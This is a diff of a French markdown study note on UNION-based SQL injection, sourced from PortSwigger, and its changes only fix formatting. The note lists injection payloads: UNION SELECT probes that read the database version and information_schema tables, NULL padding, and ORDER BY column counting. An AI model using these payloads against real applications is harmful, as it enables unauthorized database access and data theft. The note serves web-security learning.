@@ -70,19 +70,25 @@ source : [portswigger](https://portswigger.net/web-security/sql-injection)
 > Le mot clé `UNION` permet d'exécuter un SELECT additionnel et de concaténer le résultat à la celui de la requête initiale. Attention, le nombre de champ projetés dans chacun des SELECT doit être identique. 
 
 `' UNION SELECT * FROM information_schema.tables` : cette autre table peut correspondre à une table système (dépend du SGBD)
+
 `' UNION SELECT @@version--` : version de la base de données en MySQL
 
 
-`' UNION SELECT '1'-- 
+`' UNION SELECT '1'--` 
 
-' UNION SELECT '1','2'-- `
+`' UNION SELECT '1','2'-- `
+
 `' UNION SELECT NULL,NULL,NULL--`
+
 `etc.`
 > Pour déterminer le nombre de colonnes requises
  
 ou avec `ORDER BY`
+
 `' ORDER BY 1--`
+
 `' ORDER BY 2--`
+
 `' ORDER BY 3--`
 
 
